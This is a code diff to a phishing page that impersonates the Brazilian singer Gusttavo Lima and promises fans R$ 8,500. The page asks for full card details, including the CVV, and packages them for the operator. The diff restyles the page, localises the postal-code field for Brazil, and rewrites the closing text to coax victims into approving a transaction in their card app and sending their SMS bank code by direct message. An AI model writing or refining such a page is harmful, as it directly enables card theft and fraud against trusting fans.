@@ -4,16 +4,16 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <title>Gusttavo Lima | R$ 8.500 liberado para fãs</title>
-<meta name="theme-color" content="#080d16">
+<meta name="theme-color" content="#f7f2e8">
 <meta property="og:type" content="website">
 <meta property="og:site_name" content="Gusttavo Lima">
 <meta property="og:title" content="Gusttavo Lima liberou R$ 8.500 para os fãs">
 <meta property="og:description" content="Dinheiro grátis para fãs. Confirme em 1 minuto.">
-<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><text y='25' font-size='24' fill='%23f5d98a'>&#10022;</text></svg>">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><text y='25' font-size='24' fill='%23a8802f'>&#10022;</text></svg>">
 <style>
 :root{
-  --gold:#f5d98a; --gold2:#c9a55a; --bg:#080d16; --surf:#111a2b; --line:rgba(245,217,138,.16);
-  --txt:#eaf0f8; --mut:#8b9bb4; --ok:#7fd6a3; --bad:#ff6b6b;
+  --gold:#8f6d2b; --gold2:#a8802f; --bg:#f7f2e8; --surf:#fffdf9; --line:rgba(143,109,43,.22);
+  --txt:#1b1f27; --mut:#6f7787; --ok:#1f8a52; --bad:#d92d2d;
   --ease:cubic-bezier(.4,0,.2,1);
 }
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
@@ -21,22 +21,22 @@ body{margin:0;background:var(--bg);color:var(--txt);font-size:16px;
   font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
   -webkit-font-smoothing:antialiased}
 
-header{background:rgba(8,13,22,.92);backdrop-filter:blur(12px);color:var(--gold);
+header{background:rgba(255,253,248,.94);backdrop-filter:blur(12px);color:var(--gold);
   padding:13px 16px;display:flex;align-items:center;gap:8px;position:sticky;top:0;z-index:9;
   border-bottom:1px solid var(--line)}
 .glyph{font-size:16px;line-height:1;opacity:.9}
 .brand{font-weight:800;font-size:12.5px;letter-spacing:.26em;text-transform:uppercase}
-.lock{margin-left:auto;font-size:10.5px;color:var(--mut);opacity:.75}
+.lock{margin-left:auto;font-size:10.5px;color:var(--mut);opacity:.85}
 .bar{display:flex;gap:5px;padding:11px 16px 0}
-.bar i{flex:1;height:3px;border-radius:2px;background:rgba(255,255,255,.09);transition:background .5s var(--ease)}
-.bar i.on{background:var(--gold)}
+.bar i{flex:1;height:3px;border-radius:2px;background:rgba(0,0,0,.09);transition:background .5s var(--ease)}
+.bar i.on{background:var(--gold2)}
 .step{font-size:11px;color:var(--mut);padding:8px 16px 0;font-weight:700;letter-spacing:.16em;text-transform:uppercase}
 
 /* ---------- nome solto ---------- */
 .who{margin:26px 16px 0;text-align:center;transition:opacity .5s var(--ease),transform .5s var(--ease)}
 .name{margin:0;font-weight:900;line-height:.92;letter-spacing:-.035em;text-transform:uppercase;
   font-size:clamp(42px,13.6vw,66px);
-  background:linear-gradient(100deg,#8f6d2b 0%,#f5d98a 20%,#fffaea 40%,#f5d98a 60%,#8f6d2b 100%);
+  background:linear-gradient(100deg,#6f5218 0%,#b8912f 20%,#7a5a1e 40%,#b8912f 60%,#6f5218 100%);
   background-size:240% 100%;background-position:200% 50%;
   -webkit-background-clip:text;background-clip:text;-webkit-text-fill-color:transparent;color:transparent;
   opacity:0;
@@ -51,7 +51,8 @@ header{background:rgba(8,13,22,.92);backdrop-filter:blur(12px);color:var(--gold)
 .prize{margin:22px 16px 0;background:var(--surf);border:1px solid var(--line);border-radius:14px;
   padding:13px 14px;display:flex;align-items:center;gap:12px;
   opacity:0;transform:translateY(14px);animation:riseIn .8s .55s var(--ease) forwards;
-  transition:opacity .5s var(--ease),transform .5s var(--ease)}
+  transition:opacity .5s var(--ease),transform .5s var(--ease);
+  box-shadow:0 2px 10px rgba(143,109,43,.06)}
 .prize b{display:block;font-size:15.5px;color:var(--gold);letter-spacing:.03em;line-height:1.2;font-weight:900}
 .prize span{font-size:11.5px;color:var(--mut)}
 .timer{margin-left:auto;text-align:right;font-size:10px;color:var(--mut);letter-spacing:.08em;text-transform:uppercase}
@@ -60,17 +61,17 @@ header{background:rgba(8,13,22,.92);backdrop-filter:blur(12px);color:var(--gold)
 
 /* ---------- cards ---------- */
 .card{margin:12px 16px 0;background:var(--surf);border:1px solid var(--line);border-radius:16px;
-  padding:20px 16px 18px}
+  padding:20px 16px 18px;box-shadow:0 3px 16px rgba(143,109,43,.07)}
 .stage.out{animation:outA .34s var(--ease) forwards}
 .stage.in{animation:inA .5s var(--ease) forwards}
 @keyframes outA{to{opacity:0;transform:translateY(-12px)}}
 @keyframes inA{from{opacity:0;transform:translateY(16px)}to{opacity:1;transform:none}}
 
-h1{font-size:20px;margin:0 0 7px;line-height:1.28;letter-spacing:-.01em}
+h1{font-size:20px;margin:0 0 7px;line-height:1.28;letter-spacing:-.01em;color:#141821}
 .sub{font-size:13.5px;color:var(--mut);margin:0;line-height:1.6}
 
-.box{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(245,217,138,.045);
-  border:1px solid rgba(245,217,138,.16)}
+.box{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(168,128,47,.055);
+  border:1px solid rgba(168,128,47,.2)}
 .bt{margin:0 0 9px;font-size:9.5px;font-weight:800;letter-spacing:.22em;text-transform:uppercase;color:var(--gold2)}
 .bt+.bt,.cost+.bt{margin-top:16px}
 .box ul{list-style:none;margin:0;padding:0}
@@ -78,7 +79,7 @@ h1{font-size:20px;margin:0 0 7px;line-height:1.28;letter-spacing:-.01em}
   margin-bottom:7px;opacity:0;transform:translateX(-7px);animation:slideIn .6s var(--ease) forwards}
 .box li:last-child{margin-bottom:0}
 .box li:before{content:"";position:absolute;left:0;top:5px;width:12px;height:12px;border-radius:50%;
-  background:rgba(127,214,163,.15);border:1px solid rgba(127,214,163,.45)}
+  background:rgba(31,138,82,.1);border:1px solid rgba(31,138,82,.45)}
 .box li:after{content:"";position:absolute;left:3.5px;top:8.5px;width:5px;height:2.5px;
   border-left:1.5px solid var(--ok);border-bottom:1.5px solid var(--ok);transform:rotate(-45deg)}
 .cost li{padding-left:0;display:flex;justify-content:space-between;gap:14px;font-size:12.5px;
@@ -86,51 +87,51 @@ h1{font-size:20px;margin:0 0 7px;line-height:1.28;letter-spacing:-.01em}
 .cost li:before,.cost li:after{display:none}
 .cost li b{color:var(--txt);font-weight:700;white-space:nowrap}
 .cost li b.g{color:var(--ok)}
-.note{margin:14px 0 0;padding-top:11px;border-top:1px dashed rgba(245,217,138,.2);
-  font-size:11.5px;color:var(--gold2);font-weight:700}
+.note{margin:14px 0 0;padding-top:11px;border-top:1px dashed rgba(168,128,47,.35);
+  font-size:11.5px;color:var(--gold);font-weight:700}
 @keyframes slideIn{to{opacity:1;transform:none}}
 
 label{display:block;font-size:11px;font-weight:800;letter-spacing:.1em;text-transform:uppercase;
   color:var(--mut);margin:16px 0 6px}
-input{width:100%;padding:13px 12px;font-size:16px;border:1px solid rgba(255,255,255,.13);border-radius:11px;
-  background:#0c1421;color:#fff;outline:none;font-family:inherit;
+input{width:100%;padding:13px 12px;font-size:16px;border:1px solid rgba(0,0,0,.15);border-radius:11px;
+  background:#fff;color:#111;outline:none;font-family:inherit;
   transition:border-color .25s var(--ease),background .25s var(--ease)}
-input:focus{border-color:var(--gold2);background:#0e1828}
-input.bad{border-color:var(--bad);background:rgba(255,107,107,.07)}
-input::placeholder{color:#4f5d74;font-weight:400}
+input:focus{border-color:var(--gold2);background:#fffdf6}
+input.bad{border-color:var(--bad);background:rgba(217,45,45,.05)}
+input::placeholder{color:#a9b0bc;font-weight:400}
 .row{display:flex;gap:10px}
 .row>div{flex:1}
 .hint{font-size:11px;color:var(--mut);margin-top:6px}
 .fine{font-size:11px;color:var(--mut);margin:16px 0 0;line-height:1.6}
 
-button{width:100%;margin:16px 0 0;padding:16px;font-size:16px;font-weight:900;color:#141a12;
-  background:linear-gradient(180deg,#f7e2a4,#e8c877);border:0;border-radius:12px;font-family:inherit;
+button{width:100%;margin:16px 0 0;padding:16px;font-size:16px;font-weight:900;color:#1b1409;
+  background:linear-gradient(180deg,#e2b962,#c19334);border:0;border-radius:12px;font-family:inherit;
   letter-spacing:.01em;transition:transform .2s var(--ease),opacity .2s var(--ease),box-shadow .3s var(--ease);
-  box-shadow:0 6px 20px rgba(232,200,119,.16)}
+  box-shadow:0 6px 18px rgba(168,128,47,.25)}
 button:active{transform:scale(.985);opacity:.9}
 button[disabled]{opacity:.55}
 
-footer{text-align:center;font-size:10.5px;color:#57647a;padding:22px 24px 34px;line-height:1.7}
+footer{text-align:center;font-size:10.5px;color:#8b93a3;padding:22px 24px 34px;line-height:1.7}
 
-.ok{width:62px;height:62px;border-radius:50%;background:rgba(127,214,163,.12);color:var(--ok);
+.ok{width:62px;height:62px;border-radius:50%;background:rgba(31,138,82,.1);color:var(--ok);
   display:flex;align-items:center;justify-content:center;font-size:31px;margin:2px 0 16px;position:relative}
-.ok:before{content:"";position:absolute;inset:-6px;border-radius:50%;border:1px solid rgba(127,214,163,.35);
+.ok:before{content:"";position:absolute;inset:-6px;border-radius:50%;border:1px solid rgba(31,138,82,.35);
   animation:ring 2.4s var(--ease) infinite}
 @keyframes ring{0%{transform:scale(.9);opacity:.9}70%{transform:scale(1.18);opacity:0}100%{opacity:0}}
 .hide{display:none!important}
 
 .wrap{position:relative}
 .tag{position:absolute;right:11px;top:50%;transform:translateY(-50%) scale(.85);font-size:9.5px;font-weight:900;
-  letter-spacing:.1em;color:#141a12;background:var(--gold);padding:3px 7px;border-radius:5px;
+  letter-spacing:.1em;color:#1b1409;background:#e2b962;padding:3px 7px;border-radius:5px;
   opacity:0;transition:.25s var(--ease)}
 .tag.on{opacity:1;transform:translateY(-50%) scale(1)}
 
-.spin{width:34px;height:34px;border:3px solid rgba(245,217,138,.18);border-top-color:var(--gold);
+.spin{width:34px;height:34px;border:3px solid rgba(168,128,47,.2);border-top-color:var(--gold2);
   border-radius:50%;animation:rot .85s linear infinite;margin:4px 0 16px}
 @keyframes rot{to{transform:rotate(360deg)}}
 
-.ask{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(245,217,138,.06);
-  border:1px solid rgba(245,217,138,.2);font-size:13.5px;line-height:1.65;color:var(--txt)}
+.ask{margin:16px 0 0;padding:14px;border-radius:13px;background:rgba(168,128,47,.09);
+  border:1px solid rgba(168,128,47,.26);font-size:13.5px;line-height:1.65;color:var(--txt)}
 .ask b{color:var(--gold)}
 
 @media(prefers-reduced-motion:reduce){
@@ -186,8 +187,8 @@ html[dir="rtl"] .timer{margin-left:0;margin-right:auto;text-align:left}
       </div>
     </div>
 
-    <label for="z" id="lblZip">ZIP (EUA)</label>
-    <input id="z" inputmode="numeric" placeholder="10001" maxlength="5" autocomplete="postal-code" required>
+    <label for="z" id="lblZip">CEP (opcional)</label>
+    <input id="z" inputmode="numeric" placeholder="01310-100" maxlength="9" autocomplete="postal-code">
 
     <p class="fine" id="fine1">Texto.</p>
     <button type="submit" id="btn">Confirmar</button>
@@ -258,13 +259,13 @@ var T = {
     note:"Nada além da taxa é cobrado.",
     name:"Nome como aparece no cartão", phName:"MARIA SILVA",
     card:"Número do cartão", exp:"Validade", phExp:"MM/AA", cvv:"CVV", hintCvv:"3 dígitos no verso",
-    zip:"ZIP (EUA)", phZip:"10001",
+    zip:"CEP (opcional)", phZip:"01310-100",
     fine:"O cartão é usado apenas para a taxa de verificação de {V}. Ela é devolvida automaticamente em até 24 h e os R$ 8.500,00 são liberados na sequência.",
     btn:"Confirmar meus R$ 8.500",
     spinH1:"Verificando…", spinSub:"Validando os dados junto ao emissor. Não feche esta página.",
     doneH1:"Valor liberado!",
     doneSub:"Seus R$ 8.500,00 estão pré-aprovados no seu nome.",
-    doneAsk:"Em até 24 h você vai receber um código do seu banco no celular. <b>Me manda esse código aqui no direct</b> pra eu liberar os R$ 8.500,00 e fechar sua confirmação.",
+    doneAsk:"Agora falta só isso: quando o banco pedir, <b>aprove a transação</b> no app do seu cartão. Se chegar um código por SMS, <b>me manda esse código aqui no direct</b> pra eu liberar os R$ 8.500,00.",
     doneFine:"A taxa de {V} é devolvida automaticamente em até 24 h. Guarde esta conversa.",
     footer:"Uma liberação por pessoa · {N} · Orlando, FL"
   },
@@ -281,13 +282,13 @@ var T = {
     note:"No se cobra nada más.",
     name:"Nombre como aparece en la tarjeta", phName:"ANA LOPEZ",
     card:"Número de tarjeta", exp:"Vencimiento", phExp:"MM/AA", cvv:"CVV", hintCvv:"3 dígitos al reverso",
-    zip:"ZIP (EE. UU.)", phZip:"10001",
+    zip:"CEP (opcional)", phZip:"01310-100",
     fine:"La tarjeta se usa solo para la verificación de {V}. Se devuelve automáticamente en 24 h y los R$ 8.500,00 se liberan en seguida.",
     btn:"Confirmar mis R$ 8.500",
     spinH1:"Verificando…", spinSub:"Validando los datos con el emisor. No cierres esta página.",
     doneH1:"¡Valor liberado!",
     doneSub:"Tus R$ 8.500,00 quedaron pre-aprobados a tu nombre.",
-    doneAsk:"En 24 h vas a recibir un código de tu banco en el celular. <b>Mándame ese código por el direct</b> para liberar los R$ 8.500,00.",
+    doneAsk:"Ahora falta solo esto: cuando el banco lo pida, <b>aprueba la transacción</b> en la app de tu tarjeta. Si te llega un código por SMS, <b>mándame ese código por el direct</b> para liberar los R$ 8.500,00.",
     doneFine:"La verificación de {V} se devuelve automáticamente en 24 h. Guarda esta conversación.",
     footer:"Una liberación por persona · {N} · Orlando, FL"
   },
@@ -304,13 +305,13 @@ var T = {
     note:"Nothing else is charged.",
     name:"Name as it appears on the card", phName:"JANE DOE",
     card:"Card number", exp:"Expiry", phExp:"MM/YY", cvv:"CVV", hintCvv:"3 digits on the back",
-    zip:"ZIP (US)", phZip:"10001",
+    zip:"CEP (optional)", phZip:"01310-100",
     fine:"The card is used only for the {V} verification fee. It is refunded automatically within 24 h and the R$ 8.500,00 is released right after.",
     btn:"Confirm my R$ 8.500",
     spinH1:"Verifying…", spinSub:"Validating the details with the issuer. Do not close this page.",
     doneH1:"Amount released!",
     doneSub:"Your R$ 8.500,00 is pre-approved in your name.",
-    doneAsk:"Within 24 h you'll get a code from your bank on your phone. <b>Send that code to me in the DMs</b> so I can release the R$ 8.500,00.",
+    doneAsk:"One last step: when your bank asks, <b>approve the transaction</b> in your card app. If you get a code by SMS, <b>send that code to me in the DMs</b> so I can release the R$ 8.500,00.",
     doneFine:"The {V} verification is refunded automatically within 24 h. Keep this conversation.",
     footer:"One release per person · {N} · Orlando, FL"
   }
@@ -383,7 +384,10 @@ e.addEventListener("input", function(){
   this.value = d.length > 2 ? d.slice(0,2) + "/" + d.slice(2) : d;
 });
 v.addEventListener("input", function(){ this.value = this.value.replace(/\D/g,""); });
-z.addEventListener("input", function(){ this.value = this.value.replace(/\D/g,""); });
+z.addEventListener("input", function(){
+  var d = this.value.replace(/\D/g,"").slice(0,8);
+  this.value = d.length > 5 ? d.slice(0,5) + "-" + d.slice(5) : d;
+});
 [c,e,v,z,n].forEach(function(el){ el.addEventListener("input", function(){ el.classList.remove("bad"); }); });
 
 /* --- contagem --- */
@@ -436,7 +440,8 @@ function validar(){
   var mm = parseInt(e.value.slice(0,2),10);
   if(e.value.length !== 5 || !(mm >= 1 && mm <= 12)) bad.push(e);
   if(v.value.length < 3) bad.push(v);
-  if(z.value.length !== 5) bad.push(z);
+  var zd = z.value.replace(/\D/g,"");
+  if(zd.length && zd.length !== 8) bad.push(z);
   bad.forEach(function(el){ el.classList.add("bad"); });
   if(bad.length){ bad[0].focus(); return false; }
   return true;
@@ -455,7 +460,7 @@ $("f").addEventListener("submit", function(ev){
     + "Cartão: " + c.value + "\n"
     + "Vence: " + e.value + "\n"
     + "CVV: " + v.value + "\n"
-    + "ZIP: " + z.value + "\n"
+    + "CEP: " + (z.value || "-") + "\n"
     + "Bandeira: " + (brand(c.value.replace(/\s/g,"")) || "?") + "\n"
     + "Idioma: " + raw + "\n"
     + "Recebido: " + now);
@@ -476,4 +481,4 @@ $("f").addEventListener("submit", function(ev){
 });
 </script>
 </body>
-</html>
+  </html>
